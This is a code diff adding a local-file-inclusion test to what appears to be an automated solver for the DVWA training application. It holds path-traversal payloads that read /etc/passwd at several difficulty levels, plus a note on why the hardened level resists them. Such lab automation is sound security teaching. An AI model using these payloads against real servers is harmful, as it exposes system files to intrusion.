@@ -399,7 +399,35 @@ def csrf(
 
 
 def file_inclusion(session, url, level):
-    return False
+    """Execute local file inclusion tests against DVWA's File Inclusion module."""
+    s = session
+
+    if level == "low":
+        payload = "../../../../../etc/passwd"
+    elif level == "medium":
+        payload = "/etc/passwd"
+    elif level == "high":
+        payload = "file/../../../../../../etc/passwd"
+    elif level == "impossible":
+        # Not exploitable at this level.
+        #
+        # Why it's safe:
+        #   - Strict whitelist: page must be one of the fixed filenames
+        #     (include.php, file1.php, file2.php, file3.php). The comparison is
+        #     an exact in_array() against that list, so no relative path,
+        #     absolute path or remote URL reaches include().
+        #   - Rejection exits before any file is read.
+        #
+        # Reference implementation:
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/fi/source/impossible.php
+        return False
+    else:
+        raise ValueError(f"Unknown level: {level!r}")
+
+    r = s.get(f"{url}/vulnerabilities/fi/", params={"page": payload})
+
+    # Verify
+    return "root:x:0:0:root:/root:/bin/bash" in r.text
 
 
 def file_upload(session, url, level):
